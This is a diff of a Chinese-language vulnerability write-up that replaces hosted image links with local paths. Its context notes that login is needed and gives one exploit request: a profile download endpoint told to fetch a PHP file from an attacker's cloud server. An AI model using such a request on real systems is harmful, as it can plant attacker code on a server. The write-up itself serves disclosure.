@@ -12,13 +12,13 @@
 
 **注意这里需要先登录，这处可以直接注册的**
 
-![image-20240727120206313](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407271202404.png)
+![image-20240727120206313](images/fFv0S202407271202404.png)
 
 ```java
 /user/profile/download?url=http://云服务器地址/111.php&path=1
 ```
 
-![image-20240727120241835](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407271202922.png)
+![image-20240727120241835](images/hZeNB202407271202922.png)
 
 ## 漏洞来源
 
